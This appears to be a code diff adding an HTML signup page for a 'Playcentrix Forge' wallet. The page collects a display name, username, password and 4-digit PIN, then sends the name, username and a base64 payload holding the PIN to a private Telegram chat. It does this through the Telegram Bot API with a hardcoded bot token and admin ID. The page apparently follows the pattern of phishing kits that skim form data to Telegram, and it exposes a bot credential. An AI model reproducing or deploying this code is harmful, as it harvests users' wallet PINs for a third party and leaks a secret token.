@@ -1,0 +1,206 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,minimum-scale=1,maximum-scale=1,user-scalable=no,viewport-fit=cover">
+<meta name="theme-color" content="#f4f6fb">
+<title>Playcentrix Forge</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@500;700&family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.2/css/all.min.css">
+<style>
+:root{
+  --bg:#f4f6fb;--surface:#fff;--ink:#141827;--muted:#6f7688;--line:#e8ebf3;
+  --blue:#356cf6;--blue-dark:#2453d6;--mint:#1eaa83;--red:#dc4655;
+  --radius:26px;--shadow:0 20px 55px rgba(34,48,85,.09);
+  --font:'Plus Jakarta Sans',-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;
+}
+*{box-sizing:border-box}
+body{
+  margin:0;min-height:100dvh;display:grid;place-items:center;padding:20px;
+  background:radial-gradient(ellipse at 12% 0%,rgba(53,108,246,.12),transparent 38%),var(--bg);
+  color:var(--ink);font-family:var(--font);
+}
+.card{
+  width:min(100%,460px);background:rgba(255,255,255,.95);border:1px solid var(--line);
+  border-radius:var(--radius);padding:28px 26px;box-shadow:var(--shadow);
+}
+.top{display:flex;align-items:center;justify-content:space-between;gap:12px;margin-bottom:20px}
+.brand{display:flex;align-items:center;gap:11px;font-weight:800;font-size:15px}
+.brandmark{width:36px;height:36px;border-radius:12px;display:grid;place-items:center;color:#fff;background:linear-gradient(140deg,#4c83ff,#5b55dc)}
+.pill{font-size:11px;font-weight:800;color:var(--blue);background:#edf2ff;padding:6px 10px;border-radius:999px}
+.progress{height:6px;border-radius:999px;background:#edf0f6;overflow:hidden;margin-bottom:22px}
+.fill{height:100%;width:25%;background:linear-gradient(90deg,#356cf6,#6b8cff);transition:width .3s}
+h1{margin:0 0 6px;font-size:25px;font-weight:800;letter-spacing:-1px}
+.sub{margin:0 0 20px;color:var(--muted);font-size:13px;line-height:1.55}
+.field{margin-bottom:15px}
+.row{display:flex;justify-content:space-between;margin-bottom:6px;font-size:12px;font-weight:800}
+.mono{font-family:'JetBrains Mono',monospace;color:var(--muted);font-size:11px}
+.wrap{position:relative}
+.prefix{position:absolute;left:15px;top:50%;transform:translateY(-50%);color:var(--muted);font-weight:700}
+.input{width:100%;height:48px;border-radius:14px;border:1px solid #e3e7f0;background:#f8f9fc;padding:0 15px;font-size:15px;outline:none}
+.input.has-prefix{padding-left:33px}
+.input:focus{background:#fff;border-color:var(--blue);box-shadow:0 0 0 4px rgba(53,108,246,.12)}
+.pin-row{display:grid;grid-template-columns:repeat(4,1fr);gap:10px;margin-bottom:16px}
+.pin{height:58px;border-radius:14px;border:1px solid #e3e7f0;background:#f8f9fc;text-align:center;font-family:'JetBrains Mono',monospace;font-size:22px;font-weight:700}
+.btn{width:100%;height:48px;border:0;border-radius:15px;font-weight:800;font-size:14px;cursor:pointer;display:inline-flex;align-items:center;justify-content:center;gap:8px}
+.btn-blue{background:var(--blue);color:#fff}
+.btn-mint{background:var(--mint);color:#fff}
+.btn-ghost{background:#f3f5fa;color:#2b3244;margin-top:9px}
+.btn:disabled{opacity:.55;cursor:not-allowed}
+.err{color:var(--red);font-size:12px;font-weight:700;min-height:18px;margin-bottom:8px}
+.box{background:#f4f7ff;border:1px solid #dbe4ff;border-radius:18px;padding:16px;margin-bottom:14px}
+.code{font-family:'JetBrains Mono',monospace;font-size:12px;font-weight:700;color:var(--blue-dark);word-break:break-all;margin-top:6px}
+.status{margin-top:12px;padding:12px 14px;border-radius:14px;background:#f7f8fc;border:1px solid var(--line);font-size:12px;font-weight:700;color:var(--muted)}
+.status.ok{background:#ecf9f4;border-color:#c6eee0;color:#137a5b}
+.status.err{background:#fff1f2;border-color:#ffd6da;color:#b83141}
+.hidden{display:none!important}
+</style>
+</head>
+<body>
+<main class="card">
+  <div class="top">
+    <div class="brand"><div class="brandmark"><i class="fa-solid fa-layer-group"></i></div><span>Playcentrix Forge</span></div>
+    <span class="pill" id="pill">Step 1 of 4</span>
+  </div>
+  <div class="progress"><div class="fill" id="fill"></div></div>
+
+  <section id="s1">
+    <h1>Display name</h1>
+    <p class="sub">Choose the public name for your wallet.</p>
+    <div class="field"><div class="row"><label for="name">Display Name</label><span class="mono" id="nameCnt">0/15</span></div><input id="name" class="input" maxlength="15" placeholder="Nova"></div>
+    <div id="e1" class="err"></div>
+    <button class="btn btn-blue" type="button" id="b1">Continue <i class="fa-solid fa-arrow-right"></i></button>
+  </section>
+
+  <section id="s2" class="hidden">
+    <h1>Username</h1>
+    <p class="sub">Uppercase letters auto-convert to lowercase.</p>
+    <div class="field"><div class="row"><label for="user">Username</label><span class="mono" id="userCnt">0/20</span></div><div class="wrap"><span class="prefix">@</span><input id="user" class="input has-prefix" maxlength="20" autocapitalize="none" spellcheck="false" placeholder="nova42"></div></div>
+    <div id="e2" class="err"></div>
+    <button class="btn btn-blue" type="button" id="b2">Continue <i class="fa-solid fa-arrow-right"></i></button>
+    <button class="btn btn-ghost" type="button" onclick="step(1)">Back</button>
+  </section>
+
+  <section id="s3" class="hidden">
+    <h1>Password</h1>
+    <p class="sub">At least 8 chars with a letter, number, and symbol.</p>
+    <div class="field"><div class="row"><label for="pass">Password</label><span class="mono">8–24</span></div><input id="pass" class="input" type="password" maxlength="24" placeholder="••••••••"></div>
+    <div id="e3" class="err"></div>
+    <button class="btn btn-blue" type="button" id="b3">Continue <i class="fa-solid fa-arrow-right"></i></button>
+    <button class="btn btn-ghost" type="button" onclick="step(2)">Back</button>
+  </section>
+
+  <section id="s4" class="hidden">
+    <h1>Security PIN</h1>
+    <p class="sub">Enter a 4-digit PIN.</p>
+    <div class="pin-row">
+      <input class="pin" id="p0" type="password" inputmode="numeric" maxlength="1">
+      <input class="pin" id="p1" type="password" inputmode="numeric" maxlength="1">
+      <input class="pin" id="p2" type="password" inputmode="numeric" maxlength="1">
+      <input class="pin" id="p3" type="password" inputmode="numeric" maxlength="1">
+    </div>
+    <div id="e4" class="err"></div>
+    <button class="btn btn-blue" type="button" id="b4">Generate Code <i class="fa-solid fa-bolt"></i></button>
+    <button class="btn btn-ghost" type="button" onclick="step(3)">Back</button>
+  </section>
+
+  <section id="s5" class="hidden">
+    <h1>Forge Code Ready</h1>
+    <p class="sub">Tap <strong>Send Request</strong> to send Telegram URL buttons to <strong>@Bouyuuuuu_bot</strong>.</p>
+    <div class="box"><div class="row"><span>Forge Hash</span><span class="mono" id="meta">@user</span></div><div class="code" id="hashOut"></div></div>
+    <button class="btn btn-mint" type="button" id="sendBtn"><i class="fa-solid fa-paper-plane"></i> Send Request</button>
+    <div id="status" class="status hidden"></div>
+  </section>
+</main>
+
+<script>
+const BOT_TOKEN = '7953958473:AAGI55Mwvq8U3Z1kH5Wh-PulEFU3C6LdhWE';
+const ADMIN_ID = '1561851616';
+// Must be HTTPS for Telegram URL buttons (e.g. https://your-site.github.io/approve.html)
+const APPROVE_PAGE_URL = new URL('./approve.html', window.location.href).href;
+
+const state = { displayName:'', username:'', password:'', pin:'', hash:'', approveUrl:'', denyUrl:'' };
+const $ = id => document.getElementById(id);
+
+function toBase64Url(obj) {
+  const bytes = new TextEncoder().encode(JSON.stringify(obj));
+  let bin = '';
+  for (const b of bytes) bin += String.fromCharCode(b);
+  return btoa(bin).replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
+}
+
+function step(n){
+  ['s1','s2','s3','s4','s5'].forEach((id,i)=>$(id).classList.toggle('hidden',i+1!==n));
+  $('fill').style.width = [25,50,75,100,100][n-1]+'%';
+  $('pill').textContent = n===5 ? 'Ready' : `Step ${n} of 4`;
+}
+function setStatus(msg, mode=''){
+  const el=$('status'); el.className='status'+(mode?' '+mode:''); el.textContent=msg;
+}
+
+$('name').addEventListener('input',()=>{$('nameCnt').textContent=$('name').value.length+'/15';});
+$('user').addEventListener('input',()=>{
+  const el=$('user'), start=el.selectionStart, raw=el.value;
+  const clean=raw.toLowerCase().replace(/[^a-z0-9._]/g,'');
+  if(raw!==clean){const diff=raw.length-clean.length;el.value=clean;el.setSelectionRange(Math.max(0,start-diff),Math.max(0,start-diff));}
+  $('userCnt').textContent=el.value.length+'/20';
+});
+
+for(let i=0;i<4;i++){
+  const el=$('p'+i);
+  el.addEventListener('input',()=>{el.value=el.value.replace(/\D/g,'').slice(-1);if(el.value&&i<3)$('p'+(i+1)).focus();});
+  el.addEventListener('keydown',e=>{if(e.key==='Backspace'&&!el.value&&i>0)$('p'+(i-1)).focus();});
+}
+
+$('b1').onclick=()=>{const v=$('name').value.trim();if(v.length<2){$('e1').textContent='Enter at least 2 characters.';return}$('e1').textContent='';state.displayName=v;step(2)};
+$('b2').onclick=()=>{const v=$('user').value.trim().toLowerCase();if(v.length<3){$('e2').textContent='Enter at least 3 characters.';return}$('e2').textContent='';state.username=v;step(3)};
+$('b3').onclick=()=>{const v=$('pass').value;if(v.length<8||!/[a-zA-Z]/.test(v)||!/\d/.test(v)||!/[^a-zA-Z0-9]/.test(v)){$('e3').textContent='Use 8+ chars with a letter, number, and symbol.';return}$('e3').textContent='';state.password=v;step(4)};
+$('b4').onclick=()=>{
+  const pin=[0,1,2,3].map(i=>$('p'+i).value).join('');
+  if(pin.length<4){$('e4').textContent='Enter all 4 PIN digits.';return}
+  $('e4').textContent=''; state.pin=pin;
+
+  const payload = {
+    displayName: state.displayName,
+    username: state.username,
+    pin: state.pin,
+    ts: Date.now()
+  };
+  state.hash = toBase64Url(payload);
+  state.approveUrl = `${APPROVE_PAGE_URL}#action=approve&hash=${state.hash}`;
+  state.denyUrl = `${APPROVE_PAGE_URL}#action=deny&hash=${state.hash}`;
+
+  $('meta').textContent='@'+state.username;
+  $('hashOut').textContent=state.hash;
+  step(5);
+};
+
+$('sendBtn').onclick = async ()=>{
+  $('sendBtn').disabled = true;
+  setStatus('Sending URL buttons to @Bouyuuuuu_bot...');
+  try{
+    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({
+        chat_id:ADMIN_ID,
+        parse_mode:'HTML',
+        text:`<b>Playcentrix Account Request</b>\nName: <b>${state.displayName}</b>\nUsername: <code>@${state.username}</code>\nHash: <code>${state.hash.slice(0,32)}…</code>`,
+        reply_markup:{inline_keyboard:[[
+          {text:'Approve',url:state.approveUrl},
+          {text:'Deny',url:state.denyUrl}
+        ]]}
+      })
+    });
+    const data = await res.json();
+    if(!data.ok) throw new Error(data.description || 'Telegram rejected URL button');
+    setStatus('Sent! Open the Approve or Deny button in Telegram.','ok');
+  }catch(err){
+    $('sendBtn').disabled = false;
+    setStatus(err.message || 'Failed to send Telegram message.','err');
+  }
+};
+</script>
+</body>
+</html>
